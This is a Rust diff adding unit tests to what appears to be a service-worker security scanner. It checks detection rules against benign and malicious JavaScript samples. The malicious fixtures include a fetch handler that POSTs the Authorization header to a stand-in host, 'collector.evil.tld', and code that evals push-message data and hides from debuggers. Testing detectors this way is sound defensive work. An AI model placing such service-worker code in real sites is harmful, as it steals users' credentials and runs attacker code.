@@ -1138,3 +1138,63 @@ impl<'a> Visit<'a> for SwProbeVisitor<'a> {
         }
     }
 }
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn detects_constructor_bypass_and_anti_analysis_while_allowing_benign_global_polyfill() {
+        let benign = r#"const g = new Function("return this")();"#;
+        let benign_out = run_sw_probes("https://app.example/sw.js", "https://app.example", benign, "raw");
+        assert!(benign_out.findings.is_empty());
+
+        let malicious = r#"
+            Function.prototype.toString = () => "native";
+            while (true) { debugger; }
+            self.addEventListener("push", (e) => {
+                [].constructor.constructor(e.data.text())();
+                setTimeout("eval(payload)", 10);
+            });
+        "#;
+        let mal_out = run_sw_probes(
+            "https://victim.example/sw.js",
+            "https://victim.example",
+            malicious,
+            "raw",
+        );
+        assert!(mal_out.findings.iter().any(|f| f.rule_id == "sw-dynamic-eval"));
+        assert!(mal_out.findings.iter().any(|f| f.rule_id == "sw-anti-analysis"));
+    }
+
+    #[test]
+    fn allows_same_vendor_cdn_and_flags_external_exfil() {
+        let same_vendor = r#"
+            self.addEventListener("fetch", (ev) => {
+                const auth = ev.request.headers.get("Authorization");
+                if (auth) fetch("https://clients6.google.com/drive/v2", { headers: { Authorization: auth } });
+            });
+        "#;
+        let ok = run_sw_probes(
+            "https://drive.google.com/sw.js",
+            "https://drive.google.com",
+            same_vendor,
+            "raw",
+        );
+        assert!(!ok.findings.iter().any(|f| f.rule_id == "sw-credential-exfil"));
+
+        let exfil = r#"
+            self.addEventListener("fetch", (ev) => {
+                const auth = ev.request.headers.get("Authorization");
+                if (auth) fetch("https://collector.evil.tld/drop", { method: "POST", body: auth });
+            });
+        "#;
+        let bad = run_sw_probes(
+            "https://drive.google.com/sw.js",
+            "https://drive.google.com",
+            exfil,
+            "raw",
+        );
+        assert!(bad.findings.iter().any(|f| f.rule_id == "sw-credential-exfil"));
+    }
+}
